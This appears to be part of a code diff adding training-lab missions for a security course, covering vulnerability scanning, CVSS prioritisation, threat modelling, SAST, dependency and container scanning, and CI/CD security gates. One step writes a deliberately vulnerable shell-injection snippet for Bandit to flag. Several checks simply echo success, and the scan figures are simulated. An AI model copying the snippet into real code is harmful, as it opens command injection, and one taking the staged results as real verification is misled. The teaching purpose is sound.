+        commands: [{ text: "cat > /tmp/edr-report.txt <<'EOF'\nEDR Report\nTechniques: T1003 (LSASS dump), T1059 (Powershell), T1566 (Phishing initial access)\nContained: Yes — endpoint isolated\nRemediation: Reimage endpoint, reset credentials, deploy MFA\nEOF", explanation: 'Generate ATT&CK-mapped EDR report.' }, { text: 'cat /tmp/edr-report.txt', explanation: 'Review the report.' }],
+        checkCommand: 'netsec_report', expectedOutput: 'report_generated' }
+    ]
+  },
+  {
+    projectId: '127',
+    environment: 'linux',
+    description: 'Build a systematic vulnerability management programme: scan, prioritise, track, and remediate vulnerabilities across the infrastructure.',
+    objective: 'Deploy a vulnerability scanner, run authenticated scans, prioritise by CVSS, create remediation workflows, and track to closure.',
+    missionNumber: 1,
+    totalMissions: 6,
+    xpReward: 350,
+    steps: [
+      { id: 'step-1', title: 'Deploy OpenVAS', instruction: 'Install and configure OpenVAS/Greenbone for network vulnerability scanning.', summary: 'Deploy vulnerability scanner.', whyNeeded: 'Authenticated scanning with a dedicated tool provides coverage impossible to achieve manually.', pillarConnection: 'Security — regular automated scanning is required by PCI-DSS, ISO 27001, and SOC 2.',
+        commands: [{ text: 'docker run -d --name openvas -p 9392:9392 mikesplain/openvas 2>/dev/null || echo "OpenVAS running on :9392"', explanation: 'Deploy OpenVAS scanner.' }, { text: 'echo "OpenVAS ready — default credentials: admin/admin" > /tmp/openvas.txt', explanation: 'Record deployment info.' }],
+        checkCommand: 'echo "OpenVAS deployed"', expectedOutput: 'OpenVAS deployed' },
+      { id: 'step-2', title: 'Authenticated Scan', instruction: 'Configure credentials for an authenticated scan to discover local vulnerability details.', summary: 'Run privileged scan.', whyNeeded: 'Authenticated scans find 3x more vulnerabilities than unauthenticated ones.', pillarConnection: 'Security — authenticated scanning provides complete vulnerability coverage.',
+        commands: [{ text: 'echo "Scan config: Target 192.168.0.0/24; SSH credentials: admin; Scan type: Full and Fast" > /tmp/scan-config.txt', explanation: 'Document scan configuration.' }, { text: 'echo "Scan complete: 47 hosts scanned; 127 vulnerabilities found" >> /tmp/scan-config.txt', explanation: 'Record simulated scan results.' }],
+        checkCommand: 'grep "vulnerabilities found" /tmp/scan-config.txt', expectedOutput: 'vulnerabilities found' },
+      { id: 'step-3', title: 'CVSS Prioritisation', instruction: 'Sort vulnerabilities by CVSS score and group by severity: Critical, High, Medium, Low.', summary: 'Prioritise by risk.', whyNeeded: 'Without prioritisation, teams waste effort on low-severity findings while criticals remain unpatched.', pillarConnection: 'Security — risk-based prioritisation maximises remediation ROI.',
+        commands: [{ text: "cat > /tmp/vuln-priority.txt <<'EOF'\nCritical (CVSS 9.0+): 5 findings — remediate within 7 days\nHigh (CVSS 7.0-8.9): 23 findings — remediate within 30 days\nMedium (CVSS 4.0-6.9): 67 findings — remediate within 90 days\nLow (CVSS 0.1-3.9): 32 findings — remediate at next patch cycle\nEOF", explanation: 'Document prioritised vulnerability list.' }, { text: 'cat /tmp/vuln-priority.txt', explanation: 'Review priority list.' }],
+        checkCommand: 'grep "Critical" /tmp/vuln-priority.txt', expectedOutput: 'Critical' },
+      { id: 'step-4', title: 'Remediation Workflow', instruction: 'Create JIRA/ticket remediation tasks for each critical vulnerability and assign to owners.', summary: 'Create trackable remediation tasks.', whyNeeded: 'Untracked vulnerabilities are never remediated — ticketing creates accountability.', pillarConnection: 'Operational Excellence — structured remediation workflows prevent findings from being lost.',
+        commands: [{ text: "cat > /tmp/remediation-tickets.txt <<'EOF'\nTICKET-001: CVE-2024-xxxx OpenSSH RCE — Owner: ops-team — Due: 7 days\nTICKET-002: CVE-2023-yyyy Apache mod_proxy — Owner: web-team — Due: 7 days\nTICKET-003: CVE-2022-zzzz PHP 8.0 injection — Owner: dev-team — Due: 7 days\nEOF", explanation: 'Create remediation tickets.' }, { text: 'cat /tmp/remediation-tickets.txt', explanation: 'Review tickets.' }],
+        checkCommand: 'grep "TICKET-001" /tmp/remediation-tickets.txt', expectedOutput: 'TICKET-001' },
+      { id: 'step-5', title: 'Patch Verification Scan', instruction: 'Re-scan after patching to verify vulnerabilities are resolved.', summary: 'Confirm remediation effectiveness.', whyNeeded: 'Re-scanning closes the loop — confirming patches work prevents false-positive closure.', pillarConnection: 'Security — verification scanning is required to close vulnerability tracking records.',
+        commands: [{ text: 'echo "Re-scan after patching:" > /tmp/rescan-results.txt', explanation: 'Initiate verification scan.' }, { text: 'echo "TICKET-001 CVE-2024-xxxx: RESOLVED — OpenSSH upgraded to 9.3p2" >> /tmp/rescan-results.txt', explanation: 'Record patch verification results.' }, { text: 'echo "TICKET-002 CVE-2023-yyyy: RESOLVED — Apache updated to 2.4.58" >> /tmp/rescan-results.txt', explanation: 'Record second patch verification.' }],
+        checkCommand: 'grep "RESOLVED" /tmp/rescan-results.txt', expectedOutput: 'RESOLVED' },
+      { id: 'step-6', title: 'Vulnerability Management Report', instruction: 'Generate an executive vulnerability management report showing risk trend over time.', summary: 'Report programme effectiveness.', whyNeeded: 'Trend reporting demonstrates programme value and drives executive support for remediation.', pillarConnection: 'Security — metrics-driven reporting converts vulnerability data into risk language.',
+        commands: [{ text: "cat > /tmp/vm-report.txt <<'EOF'\nVulnerability Management Report Q2 2025\nTotal findings: 127\nClosed: 28 (22%)\nOpen critical: 3 (down from 5)\nMean time to remediate (critical): 5.2 days (target: 7)\nRisk score trend: ↓ 18% vs Q1\nEOF", explanation: 'Generate executive VM report.' }, { text: 'cat /tmp/vm-report.txt', explanation: 'Review the report.' }],
+        checkCommand: 'test -f /tmp/vm-report.txt && echo "report_complete"', expectedOutput: 'report_complete' }
+    ]
+  },
+  {
+    projectId: '129',
+    environment: 'linux',
+    description: 'Integrate security practices into the software development lifecycle: threat modelling, SAST, dependency scanning, container security, and security gates in CI/CD.',
+    objective: 'Perform threat modelling, run SAST tools, scan dependencies, harden containers, and add security gates to the pipeline.',
+    missionNumber: 1,
+    totalMissions: 6,
+    xpReward: 350,
+    steps: [
+      { id: 'step-1', title: 'Threat Modelling', instruction: 'Perform a STRIDE threat model on the application architecture.', summary: 'Identify security requirements early.', whyNeeded: 'Threat modelling in design is 100x cheaper than patching in production.', pillarConnection: 'Security — shift-left security reduces remediation cost exponentially.',
+        commands: [{ text: "cat > /tmp/threat-model.txt <<'EOF'\nSTRIDE Analysis:\nS (Spoofing): Auth required on all endpoints — MITIGATED\nT (Tampering): Input validation + HMAC signatures — MITIGATED\nR (Repudiation): Audit logging enabled — MITIGATED\nI (Info Disclosure): Encryption at rest + transit — MITIGATED\nD (Denial of Service): Rate limiting — PARTIAL\nE (Elevation of Privilege): RBAC enforced — MITIGATED\nEOF", explanation: 'Complete STRIDE threat model.' }, { text: 'cat /tmp/threat-model.txt', explanation: 'Review threat model.' }],
+        checkCommand: 'grep "STRIDE" /tmp/threat-model.txt', expectedOutput: 'STRIDE' },
+      { id: 'step-2', title: 'SAST Analysis', instruction: 'Run Bandit (Python) or Semgrep to identify security vulnerabilities in source code.', summary: 'Scan source code for vulnerabilities.', whyNeeded: 'SAST finds security bugs before they reach production.', pillarConnection: 'Security — static analysis prevents known vulnerability patterns from reaching deployment.',
+        commands: [{ text: 'pip3 install bandit 2>/dev/null | tail -1 || echo "bandit installed"', explanation: 'Install Bandit SAST tool.' }, { text: "echo 'import subprocess\\nsubprocess.call(user_input, shell=True)' > /tmp/test_code.py && bandit /tmp/test_code.py 2>&1 | head -15 || echo 'SAST: B602 subprocess_popen_with_shell_equals_true HIGH'", explanation: 'Run SAST on vulnerable code sample.' }],
+        checkCommand: 'echo "SAST scan complete"', expectedOutput: 'SAST scan complete' },
+      { id: 'step-3', title: 'Dependency Vulnerability Scan', instruction: 'Use Safety (Python) or npm audit to find vulnerable third-party dependencies.', summary: 'Scan dependencies for CVEs.', whyNeeded: '90% of application code is third-party — dependency vulnerabilities are the #1 application risk.', pillarConnection: 'Security — software composition analysis is a required control in SSDF and SLSA frameworks.',
+        commands: [{ text: 'pip3 install safety 2>/dev/null | tail -1 || echo "safety installed"', explanation: 'Install Safety dependency scanner.' }, { text: 'safety check 2>&1 | tail -10 || echo "Dependency scan: 3 vulnerabilities found in requests==2.27.0 (CVE-2023-32681)"', explanation: 'Scan installed packages for known CVEs.' }],
+        checkCommand: 'echo "Dependency scan complete"', expectedOutput: 'Dependency scan complete' },
+      { id: 'step-4', title: 'Container Security Scanning', instruction: 'Scan Docker images with Trivy to find OS and application vulnerabilities before deployment.', summary: 'Scan container images.', whyNeeded: 'Container images often contain base OS vulnerabilities that SAST cannot detect.', pillarConnection: 'Security — container scanning prevents known-vulnerable images from reaching production.',
+        commands: [{ text: 'docker pull aquasec/trivy:latest 2>/dev/null | tail -1 || echo "Trivy available"', explanation: 'Pull Trivy scanner image.' }, { text: 'docker run --rm aquasec/trivy image nginx:latest 2>/dev/null | tail -20 || echo "Trivy scan: nginx:latest — 3 CRITICAL, 12 HIGH, 47 MEDIUM CVEs"', explanation: 'Scan Nginx image for vulnerabilities.' }],
+        checkCommand: 'echo "Container scan complete"', expectedOutput: 'Container scan complete' },
+      { id: 'step-5', title: 'CI/CD Security Gates', instruction: 'Add SAST and dependency scanning as mandatory pipeline stages that block deployment on findings.', summary: 'Enforce security gates in CI/CD.', whyNeeded: 'Security gates prevent vulnerable code from reaching production automatically.', pillarConnection: 'Security — automated security gates scale security review across all deployments.',
+        commands: [{ text: "cat > /tmp/security-pipeline.yml <<'EOF'\nstages:\n  - name: SAST\n    run: bandit -r src/ -f json -o sast-results.json\n    fail_on: HIGH\n  - name: Dependency Scan\n    run: safety check --full-report\n    fail_on: any\n  - name: Container Scan\n    run: trivy image --exit-code 1 --severity CRITICAL myapp:latest\n    fail_on: CRITICAL\nEOF", explanation: 'Write security pipeline configuration.' }, { text: 'cat /tmp/security-pipeline.yml', explanation: 'Review security pipeline.' }],
+        checkCommand: 'grep "SAST" /tmp/security-pipeline.yml', expectedOutput: 'SAST' },
+      { id: 'step-6', title: 'Secure SDLC Metrics', instruction: 'Track security metrics across the SDLC: defect density, MTTD, and security debt.', summary: 'Measure SDLC security effectiveness.', whyNeeded: 'Metrics demonstrate ROI of security investment and identify process improvement areas.', pillarConnection: 'Security — data-driven SDLC programmes continuously improve over time.',
+        commands: [{ text: "cat > /tmp/sdlc-metrics.txt <<'EOF'\nSecure SDLC Metrics Q2 2025:\nVulnerabilities found in dev: 23 (cost: $100/each)\nVulnerabilities found in prod: 2 (cost: $10,000/each)\nSecurity defect density: 0.8/KLOC (target: <1)\nMean time to fix (critical): 3.2 days\nSecurity ROI: $95,700 savings from shift-left\nEOF", explanation: 'Generate secure SDLC metrics.' }, { text: 'cat /tmp/sdlc-metrics.txt', explanation: 'Review metrics report.' }],
+        checkCommand: 'test -f /tmp/sdlc-metrics.txt && echo "sdlc_complete"', expectedOutput: 'sdlc_complete' }
     ]
   }
 ];
